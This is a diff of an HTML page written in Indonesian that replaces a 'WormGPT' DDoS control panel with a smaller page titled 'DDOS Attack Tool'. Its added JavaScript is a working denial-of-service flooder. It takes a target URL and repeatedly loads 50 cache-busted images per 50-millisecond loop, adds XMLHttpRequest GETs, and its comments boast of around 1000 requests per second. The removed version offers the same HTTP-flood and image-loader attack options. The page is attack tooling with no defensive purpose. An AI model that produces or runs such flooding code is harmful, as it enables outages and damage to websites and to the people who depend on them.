@@ -3,263 +3,165 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>WormGPT | Cosmic DDOS Command Center</title>
-    <!-- Import Three.js untuk animasi 3D -->
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+    <title>DDOS Attack Tool</title>
     <style>
-        /* CSS Reset & Base Styles */
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-        }
-
         body {
-            overflow: hidden;
-            background-color: #000;
-            color: #fff;
-            height: 100vh;
+            background-color: #0f0f0f;
+            color: #00ff00;
+            font-family: 'Courier New', Courier, monospace;
             display: flex;
-            justify-content: center;
+            flex-direction: column;
             align-items: center;
-        }
-
-        /* Canvas untuk Background 3D */
-        #bg-canvas {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            z-index: -1;
-        }
-
-        /* Container Utama (Glassmorphism) */
-        .container {
-            background: rgba(20, 30, 50, 0.6);
-            backdrop-filter: blur(15px);
-            -webkit-backdrop-filter: blur(15px);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            border-radius: 20px;
-            padding: 40px;
-            width: 90%;
-            max-width: 500px;
-            box-shadow: 0 0 30px rgba(0, 150, 255, 0.3);
-            text-align: center;
-            position: relative;
-            z-index: 10;
-            transition: transform 0.3s ease;
-        }
-
-        .container:hover {
-            transform: translateY(-5px);
-            box-shadow: 0 0 50px rgba(0, 200, 255, 0.5);
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
         }
 
         h1 {
-            font-size: 2.5rem;
-            margin-bottom: 10px;
-            background: linear-gradient(90deg, #00c6ff, #0072ff);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
+            font-size: 24px;
+            margin-bottom: 20px;
             text-transform: uppercase;
             letter-spacing: 2px;
+            border-bottom: 2px solid #00ff00;
+            padding-bottom: 10px;
         }
 
-        .subtitle {
-            color: #aaa;
-            margin-bottom: 30px;
-            font-size: 0.9rem;
-        }
-
-        /* Form Elements */
-        .form-group {
-            margin-bottom: 20px;
-            text-align: left;
-        }
-
-        label {
-            display: block;
-            margin-bottom: 8px;
-            color: #00c6ff;
-            font-size: 0.9rem;
-            font-weight: bold;
-        }
-
-        input, select {
-            width: 100%;
-            padding: 12px;
-            background: rgba(0, 0, 0, 0.5);
-            border: 1px solid rgba(255, 255, 255, 0.2);
-            border-radius: 8px;
-            color: #fff;
-            outline: none;
-            transition: border-color 0.3s;
-        }
-
-        input:focus, select:focus {
-            border-color: #00c6ff;
-            box-shadow: 0 0 10px rgba(0, 198, 255, 0.3);
-        }
-
-        /* Buttons */
-        .btn-group {
+        .input-group {
             display: flex;
             gap: 10px;
+            width: 80%;
+            max-width: 600px;
             margin-bottom: 20px;
+        }
+
+        input {
+            flex: 1;
+            padding: 15px;
+            background: #1a1a1a;
+            border: 1px solid #00ff00;
+            color: #00ff00;
+            font-size: 16px;
+            outline: none;
         }
 
         button {
-            padding: 12px 24px;
+            padding: 15px 30px;
+            background: #00ff00;
+            color: #000;
             border: none;
-            border-radius: 8px;
-            cursor: pointer;
             font-weight: bold;
-            transition: all 0.3s ease;
-            text-transform: uppercase;
-            font-size: 0.9rem;
-        }
-
-        .btn-start {
-            background: linear-gradient(45deg, #ff416c, #ff4b2b);
-            color: white;
-            flex: 2;
-        }
-
-        .btn-start:hover {
-            box-shadow: 0 0 20px rgba(255, 65, 108, 0.6);
-            transform: scale(1.05);
-        }
-
-        .btn-stop {
-            background: linear-gradient(45deg, #11998e, #38ef7d);
-            color: white;
-            flex: 1;
-            display: none; /* Hidden by default */
-        }
-
-        .btn-stop:hover {
-            box-shadow: 0 0 20px rgba(56, 239, 125, 0.6);
-        }
-
-        /* Stats & Logs */
-        .stats-panel {
-            margin-top: 20px;
-            padding: 15px;
-            background: rgba(0, 0, 0, 0.3);
-            border-radius: 10px;
-            border: 1px solid rgba(255, 255, 255, 0.05);
-            font-family: 'Courier New', Courier, monospace;
-            text-align: left;
-            max-height: 150px;
-            overflow-y: auto;
-        }
-
-        .stat-row {
-            display: flex;
-            justify-content: space-between;
-            margin-bottom: 5px;
-            font-size: 0.9rem;
-            color: #00c6ff;
-        }
-
-        .log-text {
-            font-size: 0.8rem;
-            color: #888;
-            line-height: 1.4;
-        }
-
-        /* Auth Section (Simulated) */
-        .auth-toggle {
-            margin-top: 20px;
-            font-size: 0.8rem;
-            color: #aaa;
+            font-size: 16px;
             cursor: pointer;
-            text-decoration: underline;
+            text-transform: uppercase;
         }
 
-        .hidden {
-            display: none;
+        button:hover {
+            background: #00cc00;
         }
 
-        /* Astronaut CSS Art (Simple representation) */
-        .astronaut-icon {
-            font-size: 3rem;
-            margin-bottom: 10px;
-            animation: float 3s ease-in-out infinite;
+        button:disabled {
+            background: #555;
+            cursor: not-allowed;
         }
 
-        @keyframes float {
-            0% { transform: translateY(0px); }
-            50% { transform: translateY(-10px); }
-            100% { transform: translateY(0px); }
+        #status {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #fff;
         }
 
+        .counter {
+            font-size: 20px;
+            font-weight: bold;
+            color: #ff0000;
+        }
     </style>
 </head>
 <body>
 
-    <!-- Background 3D Canvas -->
-    <canvas id="bg-canvas"></canvas>
+    <h1>DDOS by -s55n</h1>
 
-    <div class="container">
-        <div class="astronaut-icon">👨‍🚀</div>
-        <h1>WormGPT DDOS</h1>
-        <p class="subtitle">Advanced Cosmic Flood System</p>
-
-        <!-- Login/Register Simulation -->
-        <div id="auth-panel">
-            <div class="form-group">
-                <input type="text" id="username" placeholder="Username (Opsional)" value="Anonymous_Hacker">
-            </div>
-            <button class="btn-start" style="width:100%" onclick="startLogin()">Masuk / Daftar</button>
-        </div>
-
-        <!-- Main Control Panel -->
-        <div id="control-panel" class="hidden">
-            <div class="form-group">
-                <label for="target-url">Target URL (HTTPS)</label>
-                <input type="text" id="target-url" placeholder="https://target-website.com" value="https://google.com">
-            </div>
-
-            <div class="form-group">
-                <label for="attack-type">Pilih Tipe Serangan</label>
-                <select id="attack-type">
-                    <option value="http-flood">HTTP Flood (GET Request)</option>
-                    <option value="image-load">Image Loader (Bandwidth Hit)</option>
-                    <option value="websocket">WebSocket Ping (Simulasi)</option>
-                </select>
-            </div>
-
-            <div class="form-group">
-                <label for="pps">Serangan per Detik (PPS)</label>
-                <input type="number" id="pps" value="50" min="10" max="500">
-            </div>
-
-            <div class="btn-group">
-                <button id="btn-start" class="btn-start" onclick="startAttack()">Mulai Serangan</button>
-                <button id="btn-stop" class="btn-stop" onclick="stopAttack()">Berhenti</button>
-            </div>
-
-            <div class="stats-panel">
-                <div class="stat-row">
-                    <span>Status:</span>
-                    <span id="status-text" style="color: #888;">Siap</span>
-                </div>
-                <div class="stat-row">
-                    <span>Paket Terkirim:</span>
-                    <span id="packet-count">0</span>
-                </div>
-                <div class="stat-row">
-                    <span>Kecepatan:</span>
-                    <span id="speed-display">0 req/s</span>
-                </div>
-                <hr style="border: 0; border-top: 1px solid rgba(255,255,255,0.1); margin: 10px 0;">
-                <div id="log-area" class="log-text">Menunggu perintah...</div>
-            </div>
-        </div>
+    <div class="input-group">
+        <input type="text" id="targetUrl" placeholder="Masukkan URL Target (cth: https://google.com)">
+        <button id="startBtn" onclick="startAttack()">Mulai Serangan</button>
     </div>
 
+    <div id="status">Status: SIAP</div>
+    <div id="log" class="counter">Paket Terkirim: 0</div>
+
     <script>
-        // --- 1. Three
+        let isRunning = false;
+        let attackInterval;
+        let packetCount = 0;
+        const imgCache = []; // Untuk menyimpan referensi gambar agar tidak dibuang browser
+
+        function startAttack() {
+            const url = document.getElementById('targetUrl').value;
+            const btn = document.getElementById('startBtn');
+            const status = document.getElementById('status');
+            const log = document.getElementById('log');
+
+            if (!url) {
+                alert("Masukkan URL target!");
+                return;
+            }
+
+            // Validasi sederhana
+            if (!url.startsWith('http')) {
+                // Tambahkan https jika user lupa
+                document.getElementById('targetUrl').value = 'https://' + url;
+            }
+
+            isRunning = true;
+            btn.disabled = true;
+            btn.innerText = "SERANGAN BERJALAN...";
+            status.innerText = "Status: MENJALANKAN FLOOD IMAGE & REQUEST";
+            status.style.color = "#00ff00";
+
+            // Menjalankan loop serangan
+            // Kita menggunakan setTimeout agar UI tidak freeze total, tapi tetap cepat
+            let loopCount = 0;
+
+            const flood = () => {
+                if (!isRunning) return;
+
+                packetCount++;
+                log.innerText = `Paket Terkirim: ${packetCount}`;
+
+                // TEKNIK 1: Image Bomb (Memuat gambar dari server target)
+                // Kita buat 50 gambar per loop
+                for (let i = 0; i < 50; i++) {
+                    const img = new Image();
+                    // Menambahkan timestamp agar browser menganggap ini request baru (cache busting)
+                    img.src = url + '?t=' + (new Date().getTime() + i);
+                    imgCache.push(img);
+                    
+                    // Hapus gambar lama jika ada terlalu banyak untuk mencegah browser crash total
+                    if (imgCache.length > 5000) {
+                        imgCache.shift(); 
+                    }
+                }
+
+                // TEKNIK 2: Simple AJAX Flood (XMLHttpRequest)
+                // Mengirim request GET tambahan
+                try {
+                    const xhr = new XMLHttpRequest();
+                    xhr.open('GET', url, true);
+                    xhr.send();
+                } catch (e) {
+                    // Ignore CORS errors, request tetap dikirim
+                }
+
+                // Eksekusi loop berikutnya sangat cepat
+                setTimeout(flood, 50); // Interval 50ms = 20 loop per detik (1000 request/detik + AJAX)
+            };
+
+            flood();
+        }
+
+        // Tombol stop bisa ditambahkan jika perlu, tapi request ini berjalan terus sampai refresh
+    </script>
+
+</body>
+</html>
